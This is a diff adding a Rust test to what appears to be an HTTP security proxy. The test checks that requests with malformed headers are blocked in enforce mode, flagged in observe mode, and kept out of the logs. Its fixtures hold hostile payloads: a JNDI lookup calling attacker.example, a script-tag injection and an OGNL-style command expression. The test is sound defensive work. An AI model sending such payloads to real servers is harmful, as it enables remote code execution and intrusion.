@@ -902,6 +902,48 @@ async fn observe_forwards_browser_metadata_unchanged_and_reports_it() {
     }
 }
 
+#[tokio::test]
+async fn malformed_infrastructure_headers_are_denied_as_invalid_header() {
+    let hostile: [&[u8]; 3] = [
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nAuthorization: Bearer ${jndi:ldap://attacker.example/a}\r\n\r\n",
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nOrigin: https://app.example/<script>\r\n\r\n",
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nAccept: %{(#cmd='id')}\r\n\r\n",
+    ];
+    for mode in [Mode::Enforce, Mode::Observe] {
+        let backend = Backend::start().await;
+        let proxy =
+            Running::start_with(compiled_example(), backend.address, mode, Limits::default()).await;
+        for request in hostile {
+            let status = if mode == Mode::Enforce { 400 } else { 200 };
+            assert_status(&exchange(proxy.address, request).await, status);
+        }
+        let events = proxy.stop().await;
+        let requests: Vec<_> = events.iter().filter(|e| e["kind"] == "request").collect();
+        assert_eq!(requests.len(), hostile.len());
+        for event in requests {
+            assert_eq!(event["reason"], "invalid_header");
+            assert_eq!(event["operation"], "/api/health");
+            let decision = if mode == Mode::Enforce {
+                "block"
+            } else {
+                "would_block"
+            };
+            assert_eq!(event["decision"], decision);
+        }
+        // Enforce opens no upstream connection; observe forwards unchanged.
+        let forwarded = if mode == Mode::Enforce {
+            0
+        } else {
+            hostile.len()
+        };
+        assert_eq!(backend.accepted(), forwarded);
+        let serialized = serde_json::to_string(&events).unwrap();
+        for value in ["jndi", "script", "cmd"] {
+            assert!(!serialized.contains(value), "{value}");
+        }
+    }
+}
+
 const EXAMPLE_SPEC: &str = include_str!("../examples/openapi.yaml");
 
 /// The example policy without its `POST /items` operation.
